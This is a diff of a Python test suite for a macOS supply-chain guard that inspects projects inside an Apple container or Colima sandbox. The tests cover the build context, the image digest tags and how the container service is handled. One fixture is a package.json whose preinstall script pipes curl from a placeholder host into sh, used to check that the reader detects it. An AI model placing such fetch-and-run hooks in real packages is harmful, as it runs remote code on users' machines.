@@ -5,8 +5,10 @@ Se comprueba que la VM es privada (nunca se toca un contenedor ajeno), que las �
 probado el 2026-12-28, que el aislamiento se demuestra antes de exponer datos y se vuelve a comprobar
 si cambia la configuración, y que la retirada borra los datos y no solo la máquina.
 """
+import ast
 import os
 import shutil
+import subprocess
 import sys
 import tempfile
 import time
@@ -381,16 +383,45 @@ class NoForeignContainer(AppleCase):
 
 
 class Preparation(unittest.TestCase):
-    def test_stage_context_has_recipe_and_sources(self):
-        import apple_container
+    def test_stage_context_has_only_what_the_image_uses(self):
         context = apple_container.stage_context()
-        try:
-            self.assertTrue(os.path.isfile(os.path.join(context, "src/repos/sandbox/Containerfile")))
-            self.assertTrue(os.path.isfile(os.path.join(context, "src/lib/indicators.zsh")))
-            self.assertTrue(os.path.isfile(os.path.join(context, "src/npm-guard/lockfiles.py")))
-            self.assertFalse([one for one in Path(context).rglob("__pycache__")])
-        finally:
-            shutil.rmtree(context, ignore_errors=True)
+        self.addCleanup(shutil.rmtree, context, True)
+        found = {one.relative_to(Path(context) / "src").as_posix() for one in Path(context).rglob("*") if one.is_file()}
+        lists = {"repos/data/" + name for name in apple_container.lists_store.LISTS}
+        self.assertEqual(found, {"repos/sandbox/Containerfile", *apple_container.GUEST_FILES, *lists})
+
+    def test_guest_files_are_what_the_guest_programs_import(self):
+        source = Path(__file__).resolve().parents[1] / "src"
+        found = set()
+        pending = ["repos/reader.py", "repos/guest/observer.py", "repos/guest/installed.py"]
+        while pending:
+            name = pending.pop()
+            if name in found:
+                continue
+            found.add(name)
+            for node in ast.walk(ast.parse((source / name).read_text("utf-8"))):
+                modules = ([one.name for one in node.names] if isinstance(node, ast.Import)
+                           else [node.module or ""] if isinstance(node, ast.ImportFrom) else [])
+                for module in modules:
+                    path = module.replace(".", "/") + ".py"
+                    pending += [folder + "/" + path for folder in ("repos", "lib", "npm-guard")
+                                if module and (source / folder / path).is_file()][:1]
+        self.assertEqual(sorted(apple_container.GUEST_FILES), sorted(found))
+
+    def test_the_reader_runs_with_only_the_staged_files(self):
+        context = apple_container.stage_context()
+        self.addCleanup(shutil.rmtree, context, True)
+        project = tempfile.mkdtemp(prefix="mcg-project-")
+        self.addCleanup(shutil.rmtree, project, True)
+        (Path(project) / "package.json").write_text(
+            '{"scripts": {"preinstall": "curl https://ejemplo.test/x | sh"}}', "utf-8")
+        indicators = Path(__file__).resolve().parents[1] / "src/lib/indicators.zsh"
+        env = {"PATH": "/usr/bin:/bin", **apple_container.indicators_env(indicators.read_text("utf-8"))}
+        done = subprocess.run(
+            [sys.executable, "-I", "-B", os.path.join(context, "src/repos/reader.py"), project],
+            stdout=subprocess.PIPE, stderr=subprocess.PIPE, env=env, timeout=60)
+        self.assertEqual((done.returncode, done.stderr), (0, b""))
+        self.assertIn(b"autorun", done.stdout)
 
     def test_stage_context_copies_the_effective_lists(self):
         import apple_container
@@ -522,31 +553,187 @@ class Preparation(unittest.TestCase):
         self.assertEqual(AppleContainer.NAME, "Apple container")
 
 
-class SandboxInfoImage(unittest.TestCase):
-    def test_window_info_checks_the_fixed_image_reference(self):
-        import domains
-        import sandbox_info
+class ImageReference(unittest.TestCase):
+    """La etiqueta sale de la receta y del código que va dentro de la imagen, y de nada más."""
 
-        folder = tempfile.mkdtemp(prefix="mcg-lists-")
-        self.addCleanup(shutil.rmtree, folder, True)
-        (Path(folder) / "known.txt").write_text("uno.example\n", "utf-8")
-        previous = domains.OVERLAY
-        domains.OVERLAY = folder
-        self.addCleanup(setattr, domains, "OVERLAY", previous)
+    def setUp(self):
+        self.root = apple_container.stage_context()
+        self.addCleanup(shutil.rmtree, self.root, True)
+        patch = mock.patch.object(apple_container, "_layout_root", lambda: self.root)
+        patch.start()
+        self.addCleanup(patch.stop)
+
+    def add(self, name, text="\n# otra línea\n"):
+        path = Path(self.root) / "src" / name
+        path.parent.mkdir(parents=True, exist_ok=True)
+        with open(path, "a", encoding="utf-8") as file:
+            file.write(text)
+
+    def test_it_has_a_short_digest(self):
+        self.assertRegex(apple_container.image_reference(), r"\Amac-code-guard-sandbox:[0-9a-f]{12}\Z")
+
+    def test_it_changes_with_the_recipe_and_with_each_file_inside(self):
+        seen = {apple_container.image_reference()}
+        names = ("repos/sandbox/Containerfile", *apple_container.GUEST_FILES)
+        for name in names:
+            self.add(name)
+            seen.add(apple_container.image_reference())
+        self.assertEqual(len(seen), len(names) + 1)
+
+    def test_it_does_not_change_with_the_lists_or_with_other_code(self):
+        before = apple_container.image_reference()
+        for name in ("repos/data/known.txt", "repos/data/suffixes.txt", "repos/presentation.py", "lib/checks.zsh"):
+            self.add(name)
+        self.assertEqual(apple_container.image_reference(), before)
+
+    def test_it_is_the_same_in_the_repository_and_installed(self):
+        before = apple_container.image_reference()
+        installed = tempfile.mkdtemp(prefix="mcg-installed-")
+        self.addCleanup(shutil.rmtree, installed, True)
+        for folder in ("repos", "lib", "npm-guard"):
+            shutil.copytree(os.path.join(self.root, "src", folder), os.path.join(installed, folder))
+        self.root = installed
+        self.assertEqual(apple_container.image_reference(), before)
+
+    def test_without_a_file_there_is_no_reference_and_prepare_says_so(self):
+        os.unlink(os.path.join(self.root, "src/repos/signs.py"))
+        self.assertEqual(apple_container.image_reference(), "")
+        said = []
+        with mock.patch.object(apple_container, "_run", return_value=(0, "", "")) as run:
+            engine = AppleContainer(apple_container.CLI("", container="/nonexistent/container"), self.root)
+            self.assertFalse(engine.prepare(said.append))
+        self.assertIn("No se encontró la receta del sandbox en esta instalación.", said)
+        self.assertFalse([one for one in run.call_args_list if "build" in one.args[0]])
+
+
+class FakeContainer:
+    """El programa `container`: si su servicio está encendido, y qué imágenes tiene."""
+
+    def __init__(self, images=(), running=True, starts=True, builds=True):
+        self.images, self.is_running, self.starts, self.builds = list(images), running, starts, builds
+        self.calls = []
+
+    def __call__(self, words, timeout=120.0, input=None, env=None):
+        order = tuple(words[1:])
+        self.calls.append(order)
+        if order[:2] == ("system", "status"):
+            return (0 if self.is_running else 1), "", ""
+        if order[:2] == ("system", "start"):
+            self.is_running = self.is_running or self.starts
+            return (0 if self.is_running else 1), "", ""
+        if not self.is_running:
+            return 1, "", "XPC connection error"
+        if order[:2] == ("image", "inspect"):
+            return (0 if order[2] in self.images else 1), "", ""
+        if order[:2] == ("image", "list"):
+            return 0, "\n".join(self.images) + "\n", ""
+        if order[:2] == ("image", "delete"):
+            self.images.remove(order[2])
+            return 0, "", ""
+        if order[0] == "build":
+            if self.builds:
+                self.images.append(order[order.index("-t") + 1])
+            return (0 if self.builds else 1), "", ""
+        raise AssertionError(order)
+
+    def built(self):
+        return [one for one in self.calls if one[0] == "build"]
+
+
+class Service(unittest.TestCase):
+    """Después de reiniciar la Mac, el servicio de Apple container está apagado y la imagen sigue ahí."""
+
+    NOW = "mac-code-guard-sandbox:" + "a" * 12
+
+    def prepare(self, fake, reference=NOW):
+        registry = tempfile.mkdtemp(prefix="mcg-reg-")
+        self.addCleanup(shutil.rmtree, registry, True)
+        said = []
+        with mock.patch.object(apple_container, "_run", side_effect=fake):
+            cli = apple_container.CLI(reference, container="/nonexistent/container")
+            return AppleContainer(cli, registry).prepare(said.append), said
+
+    def test_a_stopped_service_is_started_and_the_image_is_not_built_again(self):
+        fake = FakeContainer([self.NOW], running=False)
+        ready, said = self.prepare(fake)
+        self.assertTrue(ready)
+        self.assertEqual(said, ["Apple container está apagado; se enciende ahora."])
+        self.assertEqual(fake.built(), [])
+
+    def test_a_running_service_is_not_started_again(self):
+        fake = FakeContainer([self.NOW])
+        self.assertEqual(self.prepare(fake), (True, []))
+        self.assertNotIn(("system", "start"), fake.calls)
+
+    def test_if_it_does_not_start_it_says_so_and_does_not_build(self):
+        fake = FakeContainer([self.NOW], running=False, starts=False)
+        ready, said = self.prepare(fake)
+        self.assertFalse(ready)
+        self.assertEqual(said[-1], "No se pudo encender Apple container.")
+        self.assertEqual(fake.built(), [])
+
+    def test_a_new_image_replaces_the_previous_ones_of_the_guard(self):
+        others = ["alpine:3.22", "mcg-sandbox:test", "mac-code-guard-sandbox:prueba", "mi-mac-code-guard-sandbox:1.1.0",
+                  "debian@sha256:" + "b" * 64]
+        old = ["mac-code-guard-sandbox:1.1.0", "mac-code-guard-sandbox:1.1.0-" + "c" * 16,
+               "mac-code-guard-sandbox:" + "d" * 12]
+        fake = FakeContainer(others + old)
+        self.assertTrue(self.prepare(fake)[0])
+        self.assertEqual(fake.images, [*others, self.NOW])
+
+    def test_if_the_build_fails_the_previous_image_stays(self):
+        fake = FakeContainer(["mac-code-guard-sandbox:1.1.0"], builds=False)
+        self.assertFalse(self.prepare(fake)[0])
+        self.assertEqual(fake.images, ["mac-code-guard-sandbox:1.1.0"])
+
+    def test_an_image_chosen_by_hand_does_not_delete_any(self):
+        fake = FakeContainer(["mac-code-guard-sandbox:1.1.0"])
+        self.assertTrue(self.prepare(fake, "mcg-sandbox:test")[0])
+        self.assertEqual(fake.images, ["mac-code-guard-sandbox:1.1.0", "mcg-sandbox:test"])
+
+
+class SandboxInfoImage(unittest.TestCase):
+    def apple(self, fake):
+        import sandbox_info
+        answer = '[{"appName": "container", "version": "1.8.0"}]'
+
+        def run(words, **kwargs):
+            # La versión contesta también con el servicio apagado.
+            return (0, answer, "") if words[1:3] == ["system", "version"] else fake(words, **kwargs)
+
+        with mock.patch.object(apple_container, "_run", side_effect=run):
+            return sandbox_info._apple()
+
+    def test_window_info_says_if_the_service_is_stopped(self):
+        fake = FakeContainer([apple_container.image_reference()], running=False)
+        found = self.apple(fake)
+        self.assertEqual((found["usable"], found["running"], found["imageReady"]), (True, False, False))
+        self.assertNotIn(("system", "start"), fake.calls)  # mirar el estado no enciende nada
+
+    def test_window_info_finds_the_image_of_this_code(self):
+        found = self.apple(FakeContainer([apple_container.image_reference()]))
+        self.assertEqual((found["running"], found["imageReady"]), (True, True))
+        found = self.apple(FakeContainer(["mac-code-guard-sandbox:1.1.0"]))
+        self.assertEqual((found["running"], found["imageReady"]), (True, False))
+
+    def test_window_info_asks_both_engines_for_the_same_image(self):
+        import sandbox_info
         asked = []
-        seen = []
 
         class FakeCLI:
             def __init__(self, reference, version):
-                seen.append(reference)
+                asked.append(reference)
                 self.version_value = version
 
             def version(self):
                 return self.version_value
 
+            def running(self):
+                return True
+
             def image_ready(self, reference):
                 asked.append(reference)
-                return reference == "mac-code-guard-sandbox:1.1.0"
+                return True
 
         with mock.patch.object(sandbox_info.apple_container, "CLI",
                                side_effect=lambda reference: FakeCLI(reference, "1.8.0")), \
@@ -555,10 +742,9 @@ class SandboxInfoImage(unittest.TestCase):
              mock.patch.object(sandbox_info, "_find", return_value="/opt/homebrew/bin/colima"):
             apple = sandbox_info._apple()
             colima_engine = sandbox_info._colima()
-        self.assertEqual(seen, ["mac-code-guard-sandbox:1.1.0", "mac-code-guard-sandbox:1.1.0"])
-        self.assertEqual(asked, ["mac-code-guard-sandbox:1.1.0", "mac-code-guard-sandbox:1.1.0"])
-        self.assertTrue(apple["imageReady"])
-        self.assertTrue(colima_engine["imageReady"])
+        self.assertEqual(asked, [apple_container.image_reference()] * 4)
+        self.assertTrue(apple["imageReady"] and colima_engine["imageReady"])
+        self.assertTrue(apple["running"] and colima_engine["running"])
 
 
 class Ahead(unittest.TestCase):
